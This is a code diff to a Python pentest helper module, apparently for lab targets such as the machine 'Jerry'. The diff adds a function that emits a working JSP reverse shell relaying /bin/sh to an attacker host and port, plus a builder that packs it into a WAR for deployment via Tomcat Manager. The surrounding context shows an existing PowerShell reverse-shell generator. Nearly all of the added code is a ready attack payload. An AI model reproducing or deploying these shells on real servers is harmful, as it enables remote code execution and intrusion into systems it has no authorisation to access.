@@ -3,10 +3,12 @@
 from __future__ import annotations
 
 import base64
+import io
 import ipaddress
 import re
 import socket
 import subprocess
+import zipfile
 
 
 def detect_lhost() -> str:
@@ -52,6 +54,41 @@ def powershell_payload(lhost: str, lport: int) -> str:
         "$o2=$o+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($o2);"
         "$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()"
     )
+
+
+def jsp_shell_payload(lhost: str, lport: int) -> str:
+    """JSP minimal, relaie un shell /bin/sh vers lhost:lport (Tomcat Manager : WAR, Jerry)."""
+    lport = _check(lhost, lport)
+    return (
+        '<%@ page import="java.lang.*,java.util.*,java.io.*,java.net.*" %>\n'
+        "<%\n"
+        f'String host="{lhost}";int port={lport};String cmd="/bin/sh";\n'
+        "Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();\n"
+        "Socket s=new Socket(host,port);\n"
+        "InputStream pi=p.getInputStream(),pe=p.getErrorStream(),si=s.getInputStream();\n"
+        "OutputStream po=p.getOutputStream(),so=s.getOutputStream();\n"
+        "while(!s.isClosed()){\n"
+        "while(pi.available()>0)so.write(pi.read());\n"
+        "while(pe.available()>0)so.write(pe.read());\n"
+        "while(si.available()>0)po.write(si.read());\n"
+        "so.flush();po.flush();Thread.sleep(50);\n"
+        "try{p.exitValue();break;}catch(Exception e){}\n"
+        "}\n"
+        "p.destroy();s.close();\n"
+        "%>\n"
+    )
+
+
+def build_war(lhost: str, lport: int, jsp_name: str = "shell") -> tuple[str, bytes]:
+    """(nom du .jsp, contenu du .war) : un seul JSP à la racine, c'est un .war valide pour le
+    Tomcat Manager (/manager/text/deploy) — pas besoin de web.xml, le mapping *.jsp est déjà
+    dans le web.xml par défaut de Tomcat. Ouvre le shell en visitant /<app>/<jsp_name>.jsp."""
+    jsp_name = re.sub(r"[^A-Za-z0-9_-]", "", jsp_name) or "shell"
+    payload = jsp_shell_payload(lhost, lport)
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as z:
+        z.writestr(f"{jsp_name}.jsp", payload)
+    return jsp_name, buf.getvalue()
 
 
 def build_shells(lhost: str, lport: int) -> list[dict]:
